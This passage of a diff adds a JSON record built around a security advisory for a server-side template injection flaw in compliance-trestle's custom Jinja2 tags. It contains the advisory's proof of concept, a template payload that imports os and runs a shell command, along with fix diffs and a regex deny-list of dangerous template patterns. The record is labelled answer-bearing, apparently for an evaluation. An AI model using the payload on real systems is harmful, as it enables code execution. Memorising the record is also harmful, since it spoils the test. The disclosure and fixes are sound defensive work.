vulnerability:\nExecute command: {{ ssp.__class__.__init__.__globals__.__builtins__.__import__('os').popen('whoami').read() }}\nEOF\n\n# Create trigger template\ncat > trigger.md.jinja << 'EOF'\n# POC: SSTI via md_clean_include tag\n\n{% md_clean_include \"malicious.md\" %}\nEOF\n\n# Create a dummy LUT file\ncat > empty.yaml << 'EOF'\nlut:\n  api_key: super_secret_token_12345\n  db_password: P@ssw0rd_2024\n  jwt_secret: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9\n  aws_access_key: AKIAIOSFODNN7EXAMPLE\n  aws_secret_key: wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\n  internal_api: https://internal.corp.example.com/api/v2/users\nEOF\n```\n\n### Execution\n\n```bash\ntrestle init\ntrestle author jinja -i trigger.md.jinja -o output.md -lut empty.yaml\n```\n\n### Observed Output\n\n```markdown\n# POC: SSTI via md_clean_include tag\n\n# Compliance Documentation\n\nTesting SSTI vulnerability:\nExecute command: root\n\n```\n\n### Expected Result\n\nThe rendered `output.md` will contain the output of the `{% for %}` loop, revealing all key-value pairs from the `lut` template context dictionary. If the commented-out object traversal line is uncommented, Python internal objects may be accessible depending on the Jinja2 version and configuration.\n\n\n## Affected Component\n\n- **File:** `trestle/core/jinja/tags.py`\n- **Class:** `MDCleanInclude` (lines 106-151)\n- **Class:** `MDSectionInclude` (lines 47-103)\n- **Function:** `MDCleanInclude.parse()` (line 115), `MDSectionInclude.parse()` (line 56)\n- **Configuring module:** `trestle/core/commands/author/jinja.py`, method `_create_jinja_environment()` (line 304)\n- **Dependency:** Jinja2 (any version) — the vulnerability is in application code, not the Jinja2 library\n\n## Fix Recommendation\n\n> **Important:** The fix for `render_template()` (removing the recursive `while` loop) was a necessary first step, but is **not sufficient**. The same root cause exists in the custom Jinja2 tags. A comprehensive fix must address ALL code paths where data is re-parsed as Jinja2 template source.\n\n### Comprehensive Fix Strategy\n\n**Step 1 (Root cause fix):** Remove all secondary Jinja2 parsing from custom tags where it is not needed:\n\n```diff\n# tags.py: MDCleanInclude.parse() — replace lines 148-151:\n- local_parser = Parser(self.environment, content)\n- top_level_output = local_parser.parse()\n- return top_level_output.body\n+ from jinja2 import nodes\n+ return [nodes.Output([nodes.TemplateData(content)])]\n```\n\n```diff\n# tags.py: MDSectionInclude.parse() — replace lines 100-103:\n- local_parser = Parser(self.environment, md_section.content.raw_text)\n- top_level_output = local_parser.parse()\n- return top_level_output.body\n+ from jinja2 import nodes\n+ return [nodes.Output([nodes.TemplateData(md_section.content.raw_text)])]\n```\n\n**Step 2 (Defense in depth):** Switch to `SandboxedEnvironment` in `_create_jinja_environment()`:\n\n```diff\n# jinja.py:304-308 — _create_jinja_environment()\n+ from jinja2.sandbox import SandboxedEnvironment\n- return Environment(\n+ return SandboxedEnvironment(\n      loader=FileSystemLoader(template_folder),\n      extensions=extensions(),\n      trim_blocks=True,\n      autoescape=True\n  )\n```\n\n**Step 3 (Input validation):** Add validation to reject input data containing Jinja2 syntax:\n\n```python\n# jinja.py: add to _run() before rendering\n_JINJA2_DANGEROUS_PATTERNS = [\n    r'\\{\\{.*__globals__',\n    r'\\{\\{.*__class__',\n    r'\\{\\{.*__mro__',\n    r'\\{\\{.*__subclasses__',\n    r'\\{\\{.*__init__',\n    r'\\{\\{.*os\\.system',\n    r'\\{\\{.*subprocess',\n    r'\\{%\\s*for\\s',\n    r'\\{%\\s*if\\s',\n]\n\ndef _validate_data_field(value: str) -> bool:\n    \"\"\"Reject data values containing suspicious Jinja2 syntax.\"\"\"\n    for pattern in _JINJA2_DANGEROUS_PATTERNS:\n        if re.search(pattern, value):\n            return False\n    return True\n```\n\n### Alternative Fix (Milder): Escape Jinja2 syntax in untrusted data\n\n```diff\n  # tags.py: before any secondary parsing\n+ import re\n+ def escape_jinja2(text: str) -> str:\n+     return re.sub(r'(\\{\\{|\\{%|\\{#)', r'\\\\\\1', text)\n+\n+ content = escape_jinja2(content)  # apply before Parser()\n  local_parser = Parser(self.environment, content)\n```",
+      "aliases": [
+        "CVE-2026-54757",
+        "PYSEC-2026-3817"
+      ],
+      "published": "2026-08-28T16:15:38Z",
+      "modified": "2026-09-10T12:25:55.209686350Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-94"
+      ],
+      "affected": [
+        {
+          "package": "compliance-trestle",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.12.4"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "package": "compliance-trestle",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "4.0.0"
+                },
+                {
+                  "fixed": "4.1.0"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/security/advisories/GHSA-jw39-3688-r4rx"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-54757"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/pull/2257"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/commit/0f82d19bd42f9cc0f1b3acd7fc3f6dafe3b6ae10"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/commit/5335ff873a2a68eb7de43df029bea09cadff22fd"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/oscal-compass/compliance-trestle"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/releases/tag/v3.12.4"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/oscal-compass/compliance-trestle/releases/tag/v4.1.0"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-jw39-3688-r4rx",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "0f82d19bd42f9cc0f1b3acd7fc3f6dafe3b6ae10",
+      "authored_at": "2026-06-24T08:49:20-04:00",
+      "committed_at": "2026-06-29T08:39:26-04:00",
+      "message": "Merge commit from fork\n\nSigned-off-by: degenaro <<email>>",
+      "url": "https://github.com/oscal-compass/compliance-trestle/commit/0f82d19bd42f9cc0f1b3acd7fc3f6dafe3b6ae10"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 2257,
+        "url": "https://github.com/oscal-compass/compliance-trestle/pull/2257",
+        "title": "fix: ssti",
+        "body": "## Types of changes\r\n\r\n<!--- What types of changes does your code introduce? Put an `x` in all the boxes that apply: -->\r\n\r\n- [ ] Hot fix (emergency fix and release)\r\n- [x] Bug fix (non-breaking change which fixes an issue)\r\n- [ ] New feature (non-breaking change which adds functionality)\r\n- [ ] Documentation (change which affects the documentation site)\r\n- [ ] Breaking change (fix or feature that would cause existing functionality to change)\r\n- [ ] Release (`develop` -> `main`)\r\n\r\n## Quality assurance (all should be covered).\r\n\r\n- [ ] My code follows the code style of this project.\r\n- [ ] Documentation for my change is up to date?\r\n- [ ] My PR meets testing requirements.\r\n- [ ] All new and existing tests passed.\r\n- [x] All commits are signed-off.\r\n\r\n<!--- Uncomment below if changes are for GitHub Actions -->\r\n\r\n<!--\r\n### How To Test\r\n\r\nIf using [act](https://github.com/nektos/act), fill in below:\r\n\r\n**act version**  \r\n\r\n**act command**\r\n```bash\r\n```\r\n-->\r\n\r\n## Summary\r\n\r\n## Key links:\r\n\r\n- [Sonar coverage](https://sonarcloud.io/dashboard?id=compliance-trestle)\r\n\r\n# Before you merge\r\n\r\n- Ensure it is a 'squash commit' if not a release.\r\n- Ensure CI is currently passing\r\n- Check sonar. If you are working for a fork a maintainer will reach out, if required.\r\n",
+        "merged_at": null,
+        "merge_commit_sha": "912ebf49033b0d8aad910700166c6c16ad84d39c"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T23:27:58+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
